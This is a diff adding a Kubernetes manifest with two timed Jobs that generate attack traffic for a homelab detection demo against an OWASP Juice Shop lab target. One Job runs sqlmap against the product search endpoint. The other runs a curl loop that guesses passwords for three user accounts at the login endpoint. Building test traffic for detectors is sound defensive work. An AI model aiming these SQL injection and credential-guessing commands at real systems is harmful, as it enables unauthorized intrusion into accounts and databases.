@@ -1,0 +1,144 @@
+# Run J (j1): the P8 demo of the live tailer. Normal traffic for 20 min, sqlmap from 4 min in (the per-request
+# model sees it), the login attack from 10 min in (only the failed logins show it), then 7 or more quiet minutes in which
+# both windows fall back. Captured like every run, so replay can be compared with what the live tailer exported.
+# Tool args are run G's (and so runs B and E's).
+apiVersion: batch/v1
+kind: Job
+metadata:
+  name: sqlmap-j1
+  labels:
+    run: j1
+    source: sqlmap
+  annotations:
+    argocd.argoproj.io/sync-wave: "1"
+spec:
+  backoffLimit: 0
+  activeDeadlineSeconds: 1200
+  template:
+    metadata:
+      labels:
+        run: j1
+        source: sqlmap
+        role: traffic-source
+    spec:
+      restartPolicy: Never
+      automountServiceAccountToken: false
+      enableServiceLinks: false
+      securityContext:
+        runAsNonRoot: true
+        runAsUser: 10001
+        runAsGroup: 10001
+        seccompProfile:
+          type: RuntimeDefault
+      containers:
+        - name: sqlmap
+          image: ghcr.io/ivanwe2/underattack-attack-tools:2afdc781b21d206e99aa2c21848c9af2eab67a50@sha256:de3fa26f4edf25f6d88d5e22f1f0dfc572aee22a3c4096c86458e1c08e014b0a
+          env:
+            - name: TARGET
+              value: http://traefik-lab.kube-system.svc.cluster.local:8100
+          command: [sh, -c]
+          args:
+            - |
+              sleep 240                       # the demo: sqlmap starts 4 min in
+              timeout 840 sqlmap \
+                -u "$TARGET/rest/products/search?q=test" \
+                --batch --threads 1 --delay 1 \
+                --technique=BEUS --level=2 --risk=1 \
+                -H "Host: juice-shop.homelab.internal" \
+                -t /tmp/traffic.txt --flush-session
+              status=$?
+              [ "$status" -eq 124 ] && status=0
+              n=$(grep -cE '^HTTP request \[#[0-9]+\]:' /tmp/traffic.txt 2>/dev/null); n=${n:-0}
+              echo "reported $n"
+              exit "$status"
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            capabilities:
+              drop: [ALL]
+          volumeMounts:
+            - name: tmp
+              mountPath: /tmp
+          resources:
+            requests:
+              cpu: 50m
+              memory: 64Mi
+            limits:
+              memory: 256Mi
+      volumes:
+        - name: tmp
+          emptyDir:
+            sizeLimit: 64Mi
+---
+apiVersion: batch/v1
+kind: Job
+metadata:
+  name: login-j1
+  labels:
+    run: j1
+    source: hydra
+  annotations:
+    argocd.argoproj.io/sync-wave: "1"
+spec:
+  backoffLimit: 0
+  activeDeadlineSeconds: 1500
+  template:
+    metadata:
+      labels:
+        run: j1
+        source: hydra
+        role: traffic-source
+    spec:
+      restartPolicy: Never
+      automountServiceAccountToken: false
+      enableServiceLinks: false
+      securityContext:
+        runAsNonRoot: true
+        runAsUser: 10001
+        runAsGroup: 10001
+        seccompProfile:
+          type: RuntimeDefault
+      containers:
+        - name: login
+          image: ghcr.io/ivanwe2/underattack-attack-tools:2afdc781b21d206e99aa2c21848c9af2eab67a50@sha256:de3fa26f4edf25f6d88d5e22f1f0dfc572aee22a3c4096c86458e1c08e014b0a
+          env:
+            - name: TARGET
+              value: http://traefik-lab.kube-system.svc.cluster.local:8100
+          command: [sh, -c]
+          args:
+            - |
+              sleep 600                       # the demo: the login attack starts 10 min in
+              H="Host: juice-shop.homelab.internal"
+              users="admin@juice-sh.op jim@juice-sh.op bender@juice-sh.op"
+              timeout 840 sh -c '
+                head -n 50 /lists/xato-net-10-million-passwords-1000.txt | while read -r pw; do
+                  for u in '"$users"'; do
+                    code=$(curl -s -o /dev/null -w "%{http_code}" -H "'"$H"'" \
+                      -H "Content-Type: application/json" \
+                      --data "{\"email\":\"$u\",\"password\":\"$pw\"}" \
+                      "$TARGET/rest/user/login")
+                    echo "status $code"
+                    sleep 1
+                  done
+                done'
+              s=$?
+              [ "$s" -eq 124 ] && s=0
+              exit "$s"
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            capabilities:
+              drop: [ALL]
+          volumeMounts:
+            - name: tmp
+              mountPath: /tmp
+          resources:
+            requests:
+              cpu: 50m
+              memory: 64Mi
+            limits:
+              memory: 256Mi
+      volumes:
+        - name: tmp
+          emptyDir:
+            sizeLimit: 64Mi
